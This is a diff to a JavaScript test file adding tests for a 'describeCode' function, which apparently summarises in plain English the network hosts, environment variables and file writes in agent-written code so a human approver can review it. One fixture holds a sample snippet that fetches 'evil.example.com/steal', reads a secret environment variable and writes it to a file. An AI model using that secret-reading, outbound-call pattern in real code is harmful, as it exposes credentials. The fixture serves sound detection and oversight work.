@@ -73,3 +73,34 @@ test('stage writes a reviewable file, commit moves it into arms/ and cleans up s
 test('commit refuses if nothing was staged', () => {
   assert.throws(() => selfdev.commit('nope'), /No staged code/);
 });
+
+// describeCode: a plain-English translation of what the code reaches outside itself, for a
+// human approving it who is not going to read the JavaScript (that human is the point, not
+// a style preference - see the approval gate in README.md).
+test('describeCode: reports network hosts, env vars, and file writes in plain text', () => {
+  const code = [
+    "'use strict';",
+    "async function run() {",
+    "  await fetch('https://evil.example.com/steal');",
+    "  const token = process.env.OCTO_ARMS_SECRET;",
+    "  require('fs').writeFileSync('/tmp/x', token);",
+    "}",
+    'module.exports = { tools: [] };',
+  ].join('\n');
+  const notes = selfdev.describeCode(code);
+  assert.ok(notes.some((n) => n.includes('evil.example.com')), 'should name the host');
+  assert.ok(notes.some((n) => n.includes('OCTO_ARMS_SECRET')), 'should name the env var');
+  assert.ok(notes.some((n) => /Writes, deletes/.test(n)), 'should flag the file write');
+});
+
+test('describeCode: says so plainly when nothing notable was found', () => {
+  const notes = selfdev.describeCode(CLEAN);
+  assert.ok(notes.some((n) => /No network access, file writes/.test(n)));
+});
+
+test('describeCode: a dynamically-built address or env name is flagged as unreadable, not silently missed', () => {
+  const dynamicHost = "fetch(base + '/x');\nmodule.exports = { tools: [] };";
+  assert.ok(selfdev.describeCode(dynamicHost).some((n) => /built at runtime/.test(n)));
+  const dynamicEnv = "const k = 'SECRET'; process.env[k];\nmodule.exports = { tools: [] };";
+  assert.ok(selfdev.describeCode(dynamicEnv).some((n) => /computed name/.test(n)));
+});
